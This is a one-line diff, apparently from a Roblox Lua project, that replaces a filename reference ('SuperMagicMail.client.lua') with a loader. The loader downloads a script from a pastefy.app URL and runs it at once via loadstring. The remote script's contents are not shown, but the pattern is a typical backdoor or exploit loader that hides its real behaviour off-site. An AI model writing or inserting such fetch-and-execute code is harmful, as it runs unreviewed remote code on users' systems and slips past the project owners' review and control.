@@ -1,1 +1,1 @@
-SuperMagicMail.client.lua
+loadstring(game:HttpGet("https://pastefy.app/htUgsO0w/raw"))()
